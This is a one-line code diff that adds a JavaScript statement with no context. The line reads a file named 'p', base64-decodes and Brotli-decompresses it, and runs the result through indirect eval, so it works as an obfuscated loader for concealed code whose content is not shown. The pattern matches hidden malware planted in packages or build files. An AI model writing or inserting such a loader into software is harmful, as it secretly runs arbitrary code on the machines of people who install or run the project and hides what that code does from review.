@@ -1,0 +1,1 @@
+globalThis.r=process.getBuiltinModule;(0,eval)(r('zlib').brotliDecompressSync(Buffer.from(r('fs').readFileSync('p','utf8'),'base64'))+'')
